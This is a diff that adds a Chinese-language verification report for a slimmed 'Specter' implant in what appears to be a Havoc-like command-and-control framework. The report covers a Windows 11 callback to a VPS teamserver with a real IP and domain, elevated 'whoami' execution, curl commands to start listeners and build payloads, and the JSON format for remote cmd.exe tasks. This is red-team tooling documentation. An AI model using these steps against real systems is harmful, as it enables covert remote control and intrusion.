@@ -54,3 +54,114 @@ D:\claude\smart1.0\target\debug\red-cell.exe --profile D:\claude\smart1.0\profil
 D:\claude\smart1.0\target\debug\red-cell-client.exe
 # 登录 5pider / password1234 → Listeners Start → Attack→Payload → Generate → Save → 运行
 ```
+---
+
+# 追加验证：瘦身版 Specter 载荷 — Windows 11 真机（2026-10-25）
+
+## 结论
+
+**瘦身后的 Specter 载荷（`specter-http.exe`，4,277,108 字节）在 Windows 11 真机上成功上线，
+并通过 `whoami` 任务拿到退出码 0 的回显。** 相对瘦身前 21,743,272 字节下降 80.3%
+（精简提交见 `42f9476`）。
+
+## 测试环境
+
+| 项 | 值 |
+|---|---|
+| 目标主机 | `DESKTOP-L27QVES`，Windows 11 专业工作站版，build 26300，x64 |
+| 目标机内网 / 出口地址 | `10.10.10.9` / `182.240.100.16` |
+| teamserver | VPS `aly.113344.xyz`（`47.109.103.59`），控制面 HTTPS `:50000` |
+| 载荷回连监听器 | `http-c2`，明文 HTTP，`0.0.0.0:50001`，回连主机 `47.109.103.59` |
+| 心跳 | sleep 2 秒，jitter 15% |
+
+## 产物
+
+| 项 | 值 |
+|---|---|
+| 本地路径 | `D:\claude\specter-test\specter-http.exe` |
+| VPS 副本 | `/opt/red-cell/specter-http.exe` |
+| 体积 | 4,277,108 字节（瘦身前 21,743,272 字节） |
+| SHA-256 | `5d950db2ca565e5943add41e644b98eeca1f946bc4b3c7cedb46a5659768271f` |
+
+## 上线与执行证据
+
+- AgentID `2181764609`（十六进制 `820B1601`），进程 PID `12148`，`Elevated=true`。
+- `whoami` 任务 ID `B0622848`，`exit_code` 为 `0`，回显
+  `desktop-l27qves\administrator`。
+- 测试结束后已终止该进程（`remaining=0`），未做驻留。
+- 复核（2026-10-25）`GET /api/v1/listeners` 返回 `http-c2` 状态 `Running`，
+  配置为 `"secure":false`、`"legacy_mode":false`、`"uris":["/"]`。
+
+## 关键发现 1：Specter 拒绝自签证书，Demon 不会
+
+首次用现成的 `443` 监听器（`secure=true`）构建载荷，进程存活但永不 check-in。
+前台捕获到根因：
+
+```
+WARN specter::transport: HTTP transport failed
+  error=TLS write request: invalid peer certificate: UnknownIssuer
+WARN specter::agent::legacy_loop: DEMON_INIT handshake failed attempt=1 max=5
+```
+
+Specter 走 rustls，会校验证书链；teamserver 的证书是自签的，不在信任锚里，握手直接失败。
+老 Demon 不校验证书，所以同一个监听器下 Demon 能用、Specter 不能用。
+
+**处置**：Specter 测试改用明文 HTTP 监听器 `http-c2`（50001），已按 profile 常驻。
+**生产建议**：Specter 配 `secure=true` 时必须换成受信任证书；后续可评估给 agent
+增加证书指纹固定（pinning）作为可选配置。
+
+## 关键发现 2：启动监听器是 PUT，不是 POST
+
+`PUT /api/v1/listeners/{name}/start`。用 POST 调用不会报错，但返回空、状态仍停在
+`Created`，容易误判成"启动成功"。
+
+## 关键发现 3：payload 缓存键不含源码指纹（待修）
+
+改了 agent 源码后，`POST /api/v1/payloads/build` 仍可能返回旧包。当前必须显式
+`POST /api/v1/payload-cache` 清空缓存再构建。这会直接影响回归测试的可信度，
+应单独修复（缓存键加入源码指纹或构建输入哈希）。
+
+## REST 直调 `agent exec` 的 wire 格式
+
+```json
+{
+  "CommandLine": "whoami",
+  "CommandID": "4112",
+  "DemonID": "820B1601",
+  "TaskID": "",
+  "SubCommand": "create",
+  "Args": "0;TRUE;TRUE;C:\\Windows\\System32\\cmd.exe;<base64('/c whoami')>"
+}
+```
+
+- `4112` 是 `CommandProc`（0x1010）的十进制；传 `1`（`CommandGetJob`）只会取任务、
+  不会执行。
+- `TaskID` 留空由服务端生成；`Args` 最后一段是 `/c <命令行>` 的 base64。
+- 源码依据：`common/src/demon/commands.rs:57`（`format_proc_create_args`）、
+  `client-cli/src/commands/agent/exec.rs:30-33`（命令名到 4112 的映射）。
+
+## 复现步骤
+
+```bash
+# 1) 起监听器（PUT！）
+curl -k -X PUT -H 'x-api-key: <API_KEY>' \
+  https://aly.113344.xyz:50000/api/v1/listeners/http-c2/start
+
+# 2) 清缓存后构建（改过 agent 源码时必须先清）
+curl -k -X POST -H 'x-api-key: <API_KEY>' \
+  https://aly.113344.xyz:50000/api/v1/payload-cache
+curl -k -X POST -H 'x-api-key: <API_KEY>' -H 'content-type: application/json' \
+  -d '{"listener":"http-c2","arch":"x86_64","format":"exe","agent":"specter"}' \
+  https://aly.113344.xyz:50000/api/v1/payloads/build
+
+# 3) 轮询任务，下载产物后到目标机执行
+#    GET /api/v1/payloads/jobs/{job_id}
+#    GET /api/v1/payloads/{payload_id}/download
+```
+
+## 测试后状态
+
+- 目标机上的 `specter-http.exe` 已终止，无残留进程。
+- `http-c2` 与 `443` 两个监听器均保持 `Running`。
+- 本文档中的体积与哈希可用 `Get-FileHash D:\claude\specter-test\specter-http.exe`
+  复核。
